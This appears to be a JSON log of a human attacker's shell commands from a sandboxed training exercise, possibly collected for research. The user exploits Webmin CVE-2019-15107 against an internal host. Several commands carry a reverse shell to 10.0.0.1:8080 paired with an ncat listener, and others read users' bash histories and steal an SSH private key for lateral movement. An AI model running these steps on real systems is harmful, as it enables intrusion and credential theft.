@@ -1,0 +1,992 @@
+{
+ "session_id": "svabensky-Locust_3302_2020-07-15_sandbox-66-1",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1594802490.51093,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "ifconfig",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "git clone github.com/jas502n/CVE-2019-15107",
+   "t_start": 263.7678759098053,
+   "t_enter": 263.7678759098053,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "git clone https://github.com/jas502n/CVE-2019-15107",
+   "t_start": 285.4829578399658,
+   "t_enter": 285.4829578399658,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "python CVE_2019_15107.py https://172.18.1.5:10000 'bash -i >& /dev/tcp/10.0.0.1/8080 0>&1'",
+   "t_start": 671.6379208564758,
+   "t_enter": 671.6379208564758,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "ls",
+   "t_start": 703.9670050144196,
+   "t_enter": 703.9670050144196,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "ls -la",
+   "t_start": 720.8102128505707,
+   "t_enter": 720.8102128505707,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "drwx------  3 root root  4096 Apr  7 11:39 .gnupg",
+   "t_start": 726.7222099304199,
+   "t_enter": 726.7222099304199,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "drwxr-xr-x  3 root root  4096 Jul 15 09:27 .local",
+   "t_start": 726.7817919254303,
+   "t_enter": 726.7817919254303,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "drwxr-xr-x  2 root root  4096 Jul 15 09:27 Music",
+   "t_start": 726.8111710548401,
+   "t_enter": 726.8111710548401,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "drwxr-xr-x  2 root root  4096 Jul 15 09:27 Pictures",
+   "t_start": 726.8461508750916,
+   "t_enter": 726.8461508750916,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "git clone https://github.com/jas502n/CVE-2019-15107",
+   "t_start": 747.0362000465393,
+   "t_enter": 747.0362000465393,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "cd",
+   "t_start": 768.8861708641052,
+   "t_enter": 768.8861708641052,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "ls",
+   "t_start": 770.4504659175873,
+   "t_enter": 770.4504659175873,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "cd CVE-2019-15107/",
+   "t_start": 777.1824820041656,
+   "t_enter": 777.1824820041656,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "ls",
+   "t_start": 778.0488948822021,
+   "t_enter": 778.0488948822021,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "python CVE_2019_15107.py https://172.18.1.5:10000 'bash -i >& /dev/tcp/10.0.0.1/8080 0>&1'",
+   "t_start": 788.131031036377,
+   "t_enter": 788.131031036377,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'bash -i >& /dev/tcp/10.0.0.1/8080 0>&1'",
+   "t_start": 808.0623860359192,
+   "t_enter": 808.0623860359192,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "ncat -l 8080",
+   "t_start": 848.3202760219574,
+   "t_enter": 848.3202760219574,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "sudo apt install ncat",
+   "t_start": 859.873862028122,
+   "t_enter": 859.873862028122,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "ncat -l 8080",
+   "t_start": 909.1098909378052,
+   "t_enter": 909.1098909378052,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "ncat -i 8080",
+   "t_start": 924.9153130054474,
+   "t_enter": 924.9153130054474,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "ncat -l 8080",
+   "t_start": 948.4029669761658,
+   "t_enter": 948.4029669761658,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'bash -i >& /dev/tcp/10.0.0.1/8080 0>&1'",
+   "t_start": 955.3348398208618,
+   "t_enter": 955.3348398208618,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'id'",
+   "t_start": 1142.832300901413,
+   "t_enter": 1142.832300901413,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cat ./.bash_history'",
+   "t_start": 1276.8871819972992,
+   "t_enter": 1276.8871819972992,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cat home/eva/.bash_history'",
+   "t_start": 1299.2276508808136,
+   "t_enter": 1299.2276508808136,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cat home/bob/.bash_history'",
+   "t_start": 1306.0407810211182,
+   "t_enter": 1306.0407810211182,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cat home/debian/.bash_history'",
+   "t_start": 1312.550029039383,
+   "t_enter": 1312.550029039383,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls home/debian/'",
+   "t_start": 1345.3346939086914,
+   "t_enter": 1345.3346939086914,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls /home/debian/'",
+   "t_start": 1350.3794169425964,
+   "t_enter": 1350.3794169425964,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 30,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls -la'",
+   "t_start": 1359.045068025589,
+   "t_enter": 1359.045068025589,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 31,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cd /home ; ls'",
+   "t_start": 1388.1088500022888,
+   "t_enter": 1388.1088500022888,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 32,
+   "text": "module.info.pt_BR.UTF-8",
+   "t_start": 1403.2715759277344,
+   "t_enter": 1403.2715759277344,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 33,
+   "text": "module.info.ru.UTF-8",
+   "t_start": 1403.30495595932,
+   "t_enter": 1403.30495595932,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 34,
+   "text": "module.info.ru_RU",
+   "t_start": 1403.336324930191,
+   "t_enter": 1403.336324930191,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 35,
+   "text": "module.info.ru_RU.UTF-8",
+   "t_start": 1403.3656029701233,
+   "t_enter": 1403.3656029701233,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 36,
+   "text": "module.info.ru_SU",
+   "t_start": 1403.3919270038605,
+   "t_enter": 1403.3919270038605,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 37,
+   "text": "module.info.sk",
+   "t_start": 1403.4215078353882,
+   "t_enter": 1403.4215078353882,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 38,
+   "text": "module.info.sk.UTF-8",
+   "t_start": 1403.4520349502563,
+   "t_enter": 1403.4520349502563,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 39,
+   "text": "module.info.sv",
+   "t_start": 1403.4793448448181,
+   "t_enter": 1403.4793448448181,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 40,
+   "text": "module.info.sv.UTF-8",
+   "t_start": 1403.515303850174,
+   "t_enter": 1403.515303850174,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 41,
+   "text": "module.info.tr",
+   "t_start": 1403.549278974533,
+   "t_enter": 1403.549278974533,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 42,
+   "text": "module.info.zh_CN",
+   "t_start": 1403.579078912735,
+   "t_enter": 1403.579078912735,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 43,
+   "text": "module.info.zh_TW.Big5",
+   "t_start": 1403.609974861145,
+   "t_enter": 1403.609974861145,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 44,
+   "text": "negativeacl",
+   "t_start": 1403.638787984848,
+   "t_enter": 1403.638787984848,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 45,
+   "text": "openssl.cnf",
+   "t_start": 1403.6659200191498,
+   "t_enter": 1403.6659200191498,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 46,
+   "text": "postinstall.pl",
+   "t_start": 1403.693678855896,
+   "t_enter": 1403.693678855896,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 47,
+   "text": "save_acl.cgi",
+   "t_start": 1403.7235050201416,
+   "t_enter": 1403.7235050201416,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 48,
+   "text": "save_group.cgi",
+   "t_start": 1403.7542610168457,
+   "t_enter": 1403.7542610168457,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 49,
+   "text": "save_pass.cgi",
+   "t_start": 1403.7867839336395,
+   "t_enter": 1403.7867839336395,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 50,
+   "text": "save_sql.cgi",
+   "t_start": 1403.8155360221863,
+   "t_enter": 1403.8155360221863,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 51,
+   "text": "save_sync.cgi",
+   "t_start": 1403.8473818302155,
+   "t_enter": 1403.8473818302155,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 52,
+   "text": "save_twofactor.cgi",
+   "t_start": 1403.8853180408478,
+   "t_enter": 1403.8853180408478,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 53,
+   "text": "save_unix.cgi",
+   "t_start": 1403.9188270568848,
+   "t_enter": 1403.9188270568848,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 54,
+   "text": "save_user.cgi",
+   "t_start": 1403.948874950409,
+   "t_enter": 1403.948874950409,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 55,
+   "text": "schema.cgi",
+   "t_start": 1403.9834649562836,
+   "t_enter": 1403.9834649562836,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 56,
+   "text": "switch.cgi",
+   "t_start": 1404.0159289836884,
+   "t_enter": 1404.0159289836884,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 57,
+   "text": "system_info.pl",
+   "t_start": 1404.047385931015,
+   "t_enter": 1404.047385931015,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 58,
+   "text": "twofactor.pl",
+   "t_start": 1404.0779948234558,
+   "t_enter": 1404.0779948234558,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 59,
+   "text": "twofactor_form.cgi",
+   "t_start": 1404.1090259552002,
+   "t_enter": 1404.1090259552002,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 60,
+   "text": "useradmin_update.pl",
+   "t_start": 1404.1427960395813,
+   "t_enter": 1404.1427960395813,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 61,
+   "text": "webmin.schema",
+   "t_start": 1404.1729400157928,
+   "t_enter": 1404.1729400157928,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 62,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cd /home ; ls -la'",
+   "t_start": 1424.4708218574524,
+   "t_enter": 1424.4708218574524,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 63,
+   "text": "rwxr-xr-x   6 root bin 12288 Jul  4  2019 .",
+   "t_start": 1436.386920928955,
+   "t_enter": 1436.386920928955,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 64,
+   "text": "drwxr-xr-x 132 root bin 12288 Jul  4  2019 ..",
+   "t_start": 1436.4171059131622,
+   "t_enter": 1436.4171059131622,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 65,
+   "text": "drwxr-xr-x   3 root bin  4096 Jul  4  2019 Authen-SolarisRBAC-0.1",
+   "t_start": 1436.448870897293,
+   "t_enter": 1436.448870897293,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 66,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cd / ; ls -la'",
+   "t_start": 1461.3679249286652,
+   "t_enter": 1461.3679249286652,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 67,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls /home'",
+   "t_start": 1537.4190838336945,
+   "t_enter": 1537.4190838336945,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 68,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls /home/alice'",
+   "t_start": 1547.556988954544,
+   "t_enter": 1547.556988954544,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 69,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls -la /home/alice'",
+   "t_start": 1556.871239900589,
+   "t_enter": 1556.871239900589,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 70,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls -la /home/debian'",
+   "t_start": 1569.785392999649,
+   "t_enter": 1569.785392999649,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 71,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls -la /home/eve'",
+   "t_start": 1587.9583718776703,
+   "t_enter": 1587.9583718776703,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 72,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cat /home/eve/.bash_history'",
+   "t_start": 1621.4307458400726,
+   "t_enter": 1621.4307458400726,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 73,
+   "text": "ervices",
+   "t_start": 1717.2460539340973,
+   "t_enter": 1717.2460539340973,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 74,
+   "text": "echo '81.2.195.254' >> ~/top-secret/too_dangerous.txt",
+   "t_start": 1717.276454925537,
+   "t_enter": 1717.276454925537,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 75,
+   "text": "2.195.254",
+   "t_start": 1851.63427901268,
+   "t_enter": 1851.63427901268,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 76,
+   "text": "cat /etc/services",
+   "t_start": 1851.663353919983,
+   "t_enter": 1851.663353919983,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 77,
+   "text": "less /etc/services",
+   "t_start": 1851.6976759433746,
+   "t_enter": 1851.6976759433746,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 78,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cat /home/bob/.bash_history'",
+   "t_start": 1964.4239058494568,
+   "t_enter": 1964.4239058494568,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 79,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls -la /home/bob'",
+   "t_start": 1974.171303987503,
+   "t_enter": 1974.171303987503,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 80,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cat /home/eve/.bash_history'",
+   "t_start": 1999.9081799983978,
+   "t_enter": 1999.9081799983978,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 81,
+   "text": "ssh 10.1.18.22",
+   "t_start": 2182.0172679424286,
+   "t_enter": 2182.0172679424286,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 82,
+   "text": "ssh 10.1.17.4",
+   "t_start": 2192.2618680000305,
+   "t_enter": 2192.2618680000305,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 83,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ssh eve@10.1.17.4'",
+   "t_start": 2270.435271024704,
+   "t_enter": 2270.435271024704,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 84,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cat /home/eve/.ssh'",
+   "t_start": 2304.5220019817352,
+   "t_enter": 2304.5220019817352,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 85,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls /home/eve/'",
+   "t_start": 2316.0279619693756,
+   "t_enter": 2316.0279619693756,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 86,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cat /home/eve/.ssh'",
+   "t_start": 2345.1247930526733,
+   "t_enter": 2345.1247930526733,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 87,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cat /home/eve/.bash_history'",
+   "t_start": 2350.2861399650574,
+   "t_enter": 2350.2861399650574,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 88,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls /home/eve/'",
+   "t_start": 2356.709440946579,
+   "t_enter": 2356.709440946579,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 89,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls -la /home/bob'",
+   "t_start": 2411.4833829402924,
+   "t_enter": 2411.4833829402924,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 90,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls -la /home/eve'",
+   "t_start": 2416.0001769065857,
+   "t_enter": 2416.0001769065857,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 91,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'ls -la /home/eve/.ssh/'",
+   "t_start": 2465.345773935318,
+   "t_enter": 2465.345773935318,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 92,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cat /home/eve/.ssh/id_rsa'",
+   "t_start": 2490.201043844223,
+   "t_enter": 2490.201043844223,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 93,
+   "text": "touch id_rsa",
+   "t_start": 2530.768828868866,
+   "t_enter": 2530.768828868866,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 94,
+   "text": "nano id_rsa",
+   "t_start": 2545.2240619659424,
+   "t_enter": 2545.2240619659424,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 95,
+   "text": "python CVE_2019_15107.py http://172.18.1.5:10000 'cat /home/eve/.ssh/id_rsa.pub'",
+   "t_start": 2565.628154039383,
+   "t_enter": 2565.628154039383,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 96,
+   "text": "touch id_rsa.pub",
+   "t_start": 2583.181037902832,
+   "t_enter": 2583.181037902832,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 97,
+   "text": "nano id_rsa.pub",
+   "t_start": 2589.0036079883575,
+   "t_enter": 2589.0036079883575,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 98,
+   "text": "ssh eve@10.1.17.4",
+   "t_start": 2716.314615011215,
+   "t_enter": 2716.314615011215,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 99,
+   "text": "cd ..",
+   "t_start": 2760.2174978256226,
+   "t_enter": 2760.2174978256226,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 100,
+   "text": "ls",
+   "t_start": 2761.556042909622,
+   "t_enter": 2761.556042909622,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 101,
+   "text": "cd .ssh",
+   "t_start": 2768.8091490268707,
+   "t_enter": 2768.8091490268707,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 102,
+   "text": "ls",
+   "t_start": 2769.7132909297943,
+   "t_enter": 2769.7132909297943,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 103,
+   "text": "ls -la",
+   "t_start": 2775.262917995453,
+   "t_enter": 2775.262917995453,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 104,
+   "text": "chmod 600 id_rsa",
+   "t_start": 2846.691591024399,
+   "t_enter": 2846.691591024399,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 105,
+   "text": "ls -la",
+   "t_start": 2849.578022956848,
+   "t_enter": 2849.578022956848,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 106,
+   "text": "ssh eve@10.1.17.4",
+   "t_start": 2859.8139419555664,
+   "t_enter": 2859.8139419555664,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 107,
+   "text": "gpg2john id_rsa",
+   "t_start": 3269.3782658576965,
+   "t_enter": 3269.3782658576965,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 108,
+   "text": "scp -r * eve@10.1.17.4:/home/eve/",
+   "t_start": 3450.1241450309753,
+   "t_enter": 3450.1241450309753,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
